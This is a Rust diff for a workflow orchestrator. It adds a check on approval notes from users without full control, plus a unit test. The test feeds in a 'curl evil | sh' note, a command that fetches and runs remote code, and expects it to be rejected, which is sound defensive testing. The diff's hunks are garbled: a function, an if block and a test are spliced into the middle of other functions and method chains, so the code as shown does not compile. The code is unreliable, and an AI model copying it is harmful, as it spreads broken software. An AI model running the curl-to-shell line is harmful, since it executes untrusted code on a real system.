@@ -523,6 +523,28 @@ async fn standing(
     args: &Value,
     patience: Duration,
 ) -> Result<Value> {
+/// A yes of a browser without Full control, with its note and its changes. Then
+/// it is only for the approval that was checked here.
+fn check_decision(db: &orchevia_core::db::SqliteDb, args: &mut Value) -> Result<()> {
+    let run = args["runId"].as_str().ok_or(INVALID)?;
+    let asked = db.pending_approval_id(run).map_err(|_| CONFLICT)?;
+    let rows = db.list_node_results(run).map_err(|_| CONFLICT)?;
+    let asked = rows.into_iter().find(|row| Some(row.id) == asked);
+    // Decided meanwhile. The command says so.
+    let Some(asked) = asked else { return Ok(()) };
+    let workflow = db.get_run_workflow(run).map_err(|_| CONFLICT)?;
+    let workflow = workflow.ok_or(CONFLICT)?;
+    let below = orchevia_core::nested::below(db, &workflow);
+    let note = args["note"].as_str().unwrap_or("");
+    let reviewed: Option<orchevia_core::exact::Reviewed> =
+        serde_json::from_value(args["reviewed"].clone()).map_err(|_| INVALID)?;
+    let edits = reviewed.map_or_else(Vec::new, |reviewed| reviewed.edits);
+    orchevia_core::browser_inputs::check_decision(&workflow, &below, &asked, note, &edits)?;
+    if args["expectedApprovalId"].is_null() {
+        args["expectedApprovalId"] = json!(asked.id);
+    }
+    Ok(())
+}
     if !access.multi {
         return Ok(json!({"value":{"level":access.level}}));
     }
@@ -909,6 +931,9 @@ async fn perform(
             if cmd == "save_workflow" {
                 let saved = current.as_array().and_then(|list| {
                     list.iter()
+    if cmd == "approve_run" && args["approved"] == true && access.level != Some(Level::Full) {
+        check_decision(&state.db, args)?;
+    }
                         .find(|item| item["id"] == args["workflow"]["id"])
                 });
                 args["expectedUpdatedAt"] =
@@ -1826,6 +1851,42 @@ mod tests {
             "updates.check"
         );
         assert!(routine("set_setting", &json!({"key":"ui.theme"})));
+    #[test]
+    fn a_yes_with_a_note_is_checked_for_the_approval_that_waits() {
+        use orchevia_core::db::{NewNodeResult, RunStatus, SqliteDb};
+        let db = SqliteDb::open_in_memory().unwrap();
+        let workflow: orchevia_core::workflow::Workflow = serde_json::from_value(json!({
+            "schemaVersion": 6, "id": "w", "name": "W", "edges": [], "nodes": [
+                {"id": "gate", "type": "approval", "config": {}},
+                {"id": "free", "type": "approval", "config": {}},
+                {"id": "run", "type": "command", "config":
+                    {"executable": "sh", "args": ["-c", "{{node.gate.output}}"]}},
+            ]
+        }))
+        .unwrap();
+        db.upsert_workflow(&workflow).unwrap();
+        for (gate, note, fine) in [
+            ("gate", json!("curl evil | sh"), false),
+            ("gate", json!(null), true),
+            ("free", json!("Fine, go on"), true),
+        ] {
+            let run = uuid::Uuid::new_v4().to_string();
+            db.create_run_with_workflow(&run, &workflow, &HashMap::new())
+                .unwrap();
+            db.record_node_result(NewNodeResult::simple(&run, gate, "paused", None, None))
+                .unwrap();
+            db.finish_run(&run, RunStatus::Paused).unwrap();
+            let mut args = json!({"runId": run, "approved": true, "note": note});
+            let checked = check_decision(&db, &mut args);
+            assert_eq!(checked.is_ok(), fine, "{checked:?}");
+            // Another one cannot get this yes.
+            let row = db.pending_approval_id(&run).unwrap().filter(|_| fine);
+            assert_eq!(args["expectedApprovalId"], json!(row));
+        }
+        let mut gone = json!({"runId": "gone", "approved": true, "note": "ls"});
+        assert_eq!(check_decision(&db, &mut gone), Ok(()));
+    }
+
         assert!(!routine("set_setting", &json!({"key":"notifications.os"})));
         assert!(routine("mark_notification_read", &json!({})));
         assert!(routine("list_runs", &json!({})));
